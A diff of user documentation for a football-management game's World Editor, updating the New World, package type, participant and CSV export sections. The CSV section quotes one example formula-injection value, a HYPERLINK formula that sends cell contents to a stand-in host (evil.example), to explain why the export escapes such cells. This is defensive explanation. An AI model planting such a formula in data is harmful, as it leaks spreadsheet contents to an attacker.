@@ -14,13 +14,14 @@ From the main menu, click **World Editor**. You can start from a blank package, 
 
 The home view offers:
 
-**New Package**
-Click to open a directory picker. Choose an **empty** folder where your package will be created. The editor writes `package.json` and the standard subdirectory structure to that folder immediately.
+**New World**
+Enter a name and check the suggested ID. You can type your own ID, which also names the project folder. New worlds start with license `CC0-1.0`, minimum game version `0.3.0` and the current calendar year as the base year. You can change these in Metadata.
 
 **Open Package**
 Click to open a directory picker. Choose an **existing** package folder (one that already has a `package.json`). The editor loads all entities and validation state.
 
-**Sample Packages**
+### Sample Packages
+
 The home view also lists the bundled sample packages. Opening one copies it into an editable working directory so you can explore a complete, valid package as a starting point.
 
 ---
@@ -53,7 +54,7 @@ Fill in the package's top-level fields:
 | **Base Year** | The in-game season year. Players see this when selecting a world. Example: `2026`. |
 | **Author** | Your name or username. |
 | **License** | [SPDX license identifier](https://spdx.org/licenses/). Use `CC-BY-4.0` for attribution-required, `CC0-1.0` for public domain, or `All Rights Reserved` for proprietary. |
-| **Package Type** | `database` for a full world, `patch` for partial updates, `assets` for art-only packages. |
+| **Package Type** | Use `database` for world data, `patch` for updates and `assets` for artwork. See [how packages merge](INSTALLING_PACKAGES.md#multiple-packages-and-merging). |
 | **Min Game Version** | Minimum OFM version required to use this package. Use `0.3.0` if unsure. Leave empty for no requirement. |
 
 **Fallback League**
@@ -231,7 +232,9 @@ Each competition form has the following sections:
 - **Format Kind** — `LeagueTable`, `Knockout`, or `GroupAndKnockout`.
 
 **Participants — Explicit Mode:**
-Enter team IDs directly, one per line. All listed teams must exist in the package.
+Pick clubs from the project. A patch can also reference clubs from its base by
+ID in the [competition file](SCHEMA_REFERENCE.md#participants). Check the
+combination with `ofm-cli validate my-patch --base my-league`.
 
 **Participants — Selector Mode:**
 Choose a selector kind and its parameters:
@@ -248,13 +251,14 @@ For a complete field reference including berths, season timing, and all selector
 
 The Teams and Players sections each have an **Export CSV** button beside their search box. It writes every entity of that type — not just the ones matching the current search — to a `.csv` file you choose.
 
-Use it to bulk-edit in a spreadsheet, to diff two versions of a package, or as a plain-text backup.
+Use it to edit data in a spreadsheet or compare two versions of a package. Keep the project folder or `.ofm` file to reopen it in the editor. The editor cannot import CSV files.
 
 **Column rules:**
 
 - **The header row is the contract.** There is no version number. Columns are identified by name, so their order does not matter.
 - **An empty cell means "omitted", never zero or empty string.** It is how a package says *let the engine decide* — the same meaning a blank field has in the editor's forms.
 - **Ranges become two columns.** A team's reputation range exports as `reputationMin` and `reputationMax`, so you can sort and filter on them.
+- **The founding year is optional.** The `foundedYear` column holds the year as a number. Treat a blank cell or a missing column as an unknown year. Older exports omitted the column even when the author supplied a year.
 - **Players export whichever ability form is set.** A player carries either a single `overall` or an explicit 19-attribute block; a player with only `overall` leaves the attribute columns blank. Where both are present the attribute block is what the engine uses.
 - **Youth and first-team players share one file**, told apart by the `youth` column (blank for a first-team player).
 
@@ -265,7 +269,7 @@ Team names, cities, and stadium names are free text, so values containing commas
 Spreadsheets execute any cell whose text starts with `=`, `+`, `-` or `@`. Because a package's text can come from a package someone else authored, a name like `=HYPERLINK("http://evil.example/?x="&A1,"FC")` would stop being a name and become a live formula as soon as the file was opened. `.ofm` is a data format — installing a package must never run anything — so the export neutralises those cells.
 
 - A **text** cell that would be read as a formula is written with a leading apostrophe, which spreadsheets consume as a "treat this as text" marker. `=1+1` is written as `'=1+1` and displays as `=1+1`.
-- **Numeric columns are never escaped.** `financeMin`, `financeMax`, `reputationMin`, `reputationMax`, `age`, `overall`, `potential` and the 19 attribute columns stay plain numbers, so a club in debt exports `-2000000` and remains sortable and summable.
+- **Numeric columns are never escaped.** These include `financeMin`, `financeMax`, `reputationMin`, `reputationMax`, `foundedYear`, `age`, `overall`, `potential` and the 19 player attributes. Both starting budget bounds must be zero or higher. If a draft contains a negative bound, it stays numeric so you can sort the column to find it.
 - The escape is **reversible**. It is applied when the cell — ignoring any leading apostrophes — starts with one of the four characters, so a name the author really did write as `'=x` becomes `''=x`. To undo it, drop exactly one leading apostrophe when the remaining text starts with `=`, `+`, `-` or `@`; leave every other cell alone. A name like `'tis` is untouched in both directions.
 
 If you edit the CSV in a spreadsheet and save it back, the apostrophe is usually dropped again on write — that is expected, and a reader must accept both the escaped and unescaped spelling of the same value.
@@ -283,7 +287,9 @@ Writes all current entities and metadata to disk. No validation is performed.
 Saves the current state first, then runs the same validation the CLI uses. Results appear as a red error list below the tabs. A green success message is shown when there are no errors.
 
 **Build .ofm**
-Saves and validates the package, then opens a save dialog so you can choose where to write the `.ofm` file. If validation fails, the archive is not created and the errors are shown instead.
+Choose a path outside the project folder. The dialog suggests a filename based on
+the package ID. After you choose a path, the editor saves the project and validates it.
+If validation fails, it shows the errors and skips the archive.
 
 ---
 
